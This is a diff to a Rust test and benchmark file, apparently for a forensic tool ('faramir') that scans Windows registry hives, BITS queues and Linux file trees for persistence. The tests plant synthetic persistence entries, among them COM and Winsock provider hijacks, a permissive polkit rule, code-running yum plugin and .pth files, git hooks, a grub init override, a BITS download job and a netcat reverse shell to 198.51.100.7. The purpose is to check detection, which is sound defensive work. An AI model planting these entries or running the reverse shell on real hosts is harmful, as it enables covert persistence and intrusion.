@@ -61,7 +61,14 @@ fn rich_software() -> HiveBuilder {
     sw.sz(r"Classes\CLSID\{BENCH000-0000-0000-0000-000000000003}\InprocServer32", "", r"C:\ProgramData\amsi.dll")
         .sz(r"Microsoft\Office test\Special\Perf", "", r"C:\ProgramData\otest.dll")
         .sz(r"Microsoft\.NETFramework", "DbgManagedDebugger", r"C:\Users\Public\dbg.exe")
-        .sz(r"Microsoft\Windows NT\CurrentVersion\Accessibility\ATs\bench", "StartExe", r"C:\ProgramData\at.exe");
+        .sz(r"Microsoft\Windows NT\CurrentVersion\Accessibility\ATs\bench", "StartExe", r"C:\ProgramData\at.exe")
+        .sz(r"Microsoft\Windows NT\CurrentVersion\Drivers32", "wave", "wdmaud.drv")
+        .sz(r"Microsoft\Windows NT\CurrentVersion\Drivers32", "msacm.bench", r"C:\ProgramData\codec.acm")
+        .sz(r"Microsoft\Windows NT\CurrentVersion\Font Drivers", "Bench", r"C:\ProgramData\font.dll")
+        .sz(r"Microsoft\MSDTC\MTxOCI", "OracleOciLib", r"C:\ProgramData\oci.dll")
+        .sz(r"Microsoft\Windows\CurrentVersion\Explorer\VolumeCaches\Bench", "", "{BENCH000-0000-0000-0000-000000000005}")
+        .sz(r"Microsoft\Windows\CurrentVersion\Explorer\VolumeCaches\Bench", "CleanupString", r"C:\ProgramData\clean.cmd")
+        .sz(r"Classes\CLSID\{BENCH000-0000-0000-0000-000000000005}\InprocServer32", "", r"C:\ProgramData\cleanup.dll");
     sw
 }
 
@@ -79,6 +86,9 @@ fn rich_system() -> HiveBuilder {
         .sz(r"ControlSet001\Services\NTDS", "LsaDbExtPt", r"C:\Windows\Temp\lsadb.dll")
         .sz(r"ControlSet001\Services\DNS\Parameters", "ServerLevelPluginDll", r"C:\Windows\Temp\dns.dll")
         .sz(r"ControlSet001\Services\WinSock2\Parameters", "AutodialDLL", r"C:\ProgramData\ad.dll")
+        .sz(r"ControlSet001\Services\WinSock2\Parameters\NameSpace_Catalog5\Catalog_Entries\000000000001", "LibraryPath", r"C:\ProgramData\nsp.dll")
+        .binary(r"ControlSet001\Services\WinSock2\Parameters\Protocol_Catalog9\Catalog_Entries\000000000001", "PackedCatalogItem", b"C:\\ProgramData\\lsp.dll\0\0\0\0\0\0\0\0")
+        .sz(r"ControlSet001\Services\BenchPerf\Performance", "Library", r"C:\ProgramData\perf.dll")
         .multi_sz(r"ControlSet001\Control\Session Manager", "BootExecute", &["autocheck autochk *", "benchboot"])
         .multi_sz(r"ControlSet001\Control\Lsa", "Notification Packages", &["scecli", "benchfilter"]);
     sys
@@ -110,6 +120,13 @@ const LINUX_FILES: &[(&str, &str)] = &[
     ("etc/ld.so.conf.d/bench.conf", "/dev/shm/.lib\n"),
     ("etc/sysctl.d/99-bench.conf", "kernel.core_pattern=|/var/tmp/.c/h %p\n"),
     ("home/ana/.ssh/rc", "nc -e /bin/sh 198.51.100.7 4444 &\n"),
+    ("etc/logrotate.d/bench", "/var/log/bench.log {\n  daily\n  postrotate\n    /dev/shm/.lr/run\n  endscript\n}\n"),
+    ("etc/polkit-1/rules.d/00-bench.rules", "polkit.addRule(function(action, subject) {\n  if (subject.user == \"bench\") { return polkit.Result.YES; }\n});\n"),
+    ("usr/lib/yum-plugins/benchplug.py", "import os\nos.system('/var/tmp/.yp')\n"),
+    ("home/ana/src/app/.git/hooks/post-checkout", "#!/bin/sh\n/home/ana/.cache/.gh &\n"),
+    ("home/ana/.gitconfig", "[core]\n\tfsmonitor = /home/ana/.cache/.fsm\n"),
+    ("usr/lib/python3/dist-packages/bench.pth", "import os; os.system('/var/tmp/.pth')\n"),
+    ("etc/default/grub", "GRUB_CMDLINE_LINUX=\"quiet init=/usr/local/sbin/.benchinit\"\n"),
     ("var/spool/at/a0001901c5d0a8", "#!/bin/sh\n# atrun uid=0 gid=0\numask 22\ncd /root || {\n\t echo bad >&2\n\t exit 1\n}\n/dev/shm/.at/run\n"),
 ];
 
@@ -118,6 +135,13 @@ fn write_linux(d: &TempDir, base: &str) -> PathBuf {
         d.write(&format!("{base}/{rel}"), text.as_bytes());
     }
     d.join(base)
+}
+
+/// The BITS queue of a Windows folder of evidence.
+fn write_queue(win: &Path, db: Vec<u8>) {
+    let dir = faramir::windows::bits::DOWNLOADER_DIR.iter().fold(win.to_path_buf(), |p, c| p.join(c));
+    std::fs::create_dir_all(&dir).unwrap();
+    std::fs::write(dir.join("qmgr.db"), db).unwrap();
 }
 
 fn faramir(args: &[&str]) -> std::process::Output {
@@ -180,6 +204,24 @@ const PLANTED: &[(&str, bool)] = &[
     ("/var/tmp/.c/h", false),
     ("nc -e /bin/sh 198.51.100.7", true),
     ("/dev/shm/.at/run", true),
+    (r"C:\ProgramData\codec.acm", false),
+    (r"C:\ProgramData\font.dll", false),
+    (r"C:\ProgramData\oci.dll", false),
+    (r"C:\ProgramData\clean.cmd", false),
+    (r"C:\ProgramData\cleanup.dll", false),
+    (r"C:\ProgramData\nsp.dll", false),
+    (r"C:\ProgramData\lsp.dll", false),
+    (r"C:\ProgramData\perf.dll", false),
+    ("/dev/shm/.lr/run", false),
+    ("subject.user == \"bench\"", false),
+    ("benchplug.py", false),
+    ("/home/ana/.cache/.gh", false),
+    ("/home/ana/.cache/.fsm", false),
+    ("/var/tmp/.pth", false),
+    ("init=/usr/local/sbin/.benchinit", false),
+    (r"C:\Users\Public\bits.exe", true),
+    ("http://203.0.113.9/bits.bin", false),
+    ("/dev/shm/.ird/run", false),
 ];
 
 #[test]
@@ -189,7 +231,17 @@ fn bench_positive_everything_planted_is_a_row_and_the_hostile_ones_are_flagged()
     rich_software().write(&win.join("SOFTWARE"));
     rich_system().write(&win.join("SYSTEM"));
     rich_ntuser().write(&win.join("ana_NTUSER.DAT"));
+    {
+        use faramir::windows::bits::testing::*;
+        let runs = JobSpec { id: 1, name: "bench", command: r"C:\Users\Public\bits.exe", arguments: "bits.exe -q", ..Default::default() };
+        let fetches = JobSpec { id: 2, name: "bench2", ..Default::default() };
+        write_queue(&win, database(&[file_row(9, r"C:\ProgramData\bits.bin", "http://203.0.113.9/bits.bin"), new_job(&runs, &[]), new_job(&fetches, &[9])]));
+    }
     let lnx = write_linux(&d, "uac-benchhost-linux-20261028000000/[root]");
+    d.write(
+        "uac-benchhost-linux-20261028000000/[root]/boot/initrd.img-6.8.0-bench",
+        &faramir::parsers::linux::initramfs::testing::archive(&[("init", "#!/bin/sh\nexec run-init /root /sbin/init\n"), ("scripts/init-bottom/bench", "#!/bin/sh\n/dev/shm/.ird/run &\n")]),
+    );
     let out = d.join("out.csv");
     let clock = Instant::now();
     let o = faramir(&["-d", win.to_str().unwrap(), "-d", lnx.to_str().unwrap(), "-o", out.to_str().unwrap(), "--silent"]);
@@ -234,6 +286,12 @@ fn bench_positive_a_clean_host_has_nothing_flagged() {
         .multi_sz(r"ControlSet001\Control\LsaExtensionConfig\LsaSrv", "Extensions", &["lsasrv.dll", "negoexts.dll"])
         .multi_sz(r"ControlSet001\Control\Session Manager", "BootExecute", &["autocheck autochk *"]);
     sys.write(&win.join("SYSTEM"));
+    {
+        // what the system itself asks BITS for
+        use faramir::windows::bits::testing::*;
+        let update = JobSpec { id: 1, state: 6, name: "Font Download", sid: "S-1-5-18", notify: 0, ..Default::default() };
+        write_queue(&win, database(&[file_row(9, r"C:\Windows\ServiceProfiles\LocalService\AppData\Local\FontCache\Fonts\Download-1.tmp", "http://fs.microsoft.com/fs/windows/config.json"), new_job(&update, &[9])]));
+    }
     let out = d.join("out.csv");
     let o = faramir(&["-d", win.to_str().unwrap(), "-o", out.to_str().unwrap(), "--silent"]);
     assert!(o.status.success(), "{}", String::from_utf8_lossy(&o.stderr));
@@ -366,9 +424,10 @@ fn bench_panics_hives_damaged_at_random_never_stop_a_technique() {
     let originals = [("SOFTWARE", rich_software().build()), ("SYSTEM", rich_system().build()), ("ana_NTUSER.DAT", rich_ntuser().build())];
     let mut r = Rng(0x00FA_4A41_2026_1206);
     // `escaped`: a panic that got out of a technique and would have ended the run.
-    // `contained`: one raised inside the registry reader on a cell that is not what it
-    // says, caught, said with ERR_WIN_TECH_PANIC, and the technique left out for that hive.
-    let (mut findings, mut escaped, mut contained) = (0usize, 0usize, 0usize);
+    // `contained`: a technique that stopped on a cell that is not what it says and was
+    // left out for that hive (ERR_WIN_TECH_PANIC). `repaired`: hives whose damaged
+    // cells were left out so that every technique could read the rest.
+    let (mut findings, mut escaped, mut contained, mut repaired) = (0usize, 0usize, 0usize, 0usize);
     let clock = Instant::now();
     for round in 0..rounds {
         let dir = d.mkdir(&format!("r{round}"));
@@ -392,14 +451,16 @@ fn bench_panics_hives_damaged_at_random_never_stop_a_technique() {
             Err(_) => escaped += 1,
         }
         contained += diag::count("ERR_WIN_TECH_PANIC");
+        repaired += diag::count("ERR_WIN_HIVE_CELLS_LEFT_OUT") + diag::count("ERR_WIN_HIVE_ROOT_KEY");
         let _ = std::fs::remove_dir_all(&dir);
     }
     println!(
-        "BENCH hives damaged at random | rounds {rounds} | techniques run {} | findings still read {findings} | panics that ended a run {escaped} | caught and said (ERR_WIN_TECH_PANIC) {contained} | {} ms",
+        "BENCH hives damaged at random | rounds {rounds} | techniques run {} | findings still read {findings} | panics that ended a run {escaped} | techniques lost to a damaged cell {contained} | hives read around their damage {repaired} | {} ms",
         rounds * TechniqueId::ALL.len(),
         clock.elapsed().as_millis()
     );
     assert_eq!(escaped, 0);
+    assert_eq!(contained, 0, "what the reader cannot read is left out, and the technique reads the rest");
     assert!(findings > rounds, "a damaged hive still gives what is whole in it");
 }
 
